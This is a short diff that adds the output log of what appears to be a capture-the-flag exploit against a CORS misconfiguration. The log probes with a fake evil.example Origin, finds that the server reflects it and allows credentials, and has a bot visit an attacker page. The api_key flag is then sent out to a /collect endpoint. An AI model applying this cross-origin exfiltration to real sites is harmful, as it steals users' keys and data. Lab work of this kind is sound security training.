@@ -1,0 +1,8 @@
+[*] Probe with an arbitrary Origin header
+    Access-Control-Allow-Origin: http://evil.example
+    Access-Control-Allow-Credentials: true
+[*] Origin is reflected + credentials allowed -> exploitable from any page
+    attacker page: http://localhost:5001/page/cors.html
+    bot: {'bot': 'visited'}
+    exfil: {'args': {}, 'body': '{"api_key":"FLAG{reflected_origin_with_credentials}","user":"admin"}\n', 'path': '/collect?'}
+[+] FLAG: FLAG{reflected_origin_with_credentials}
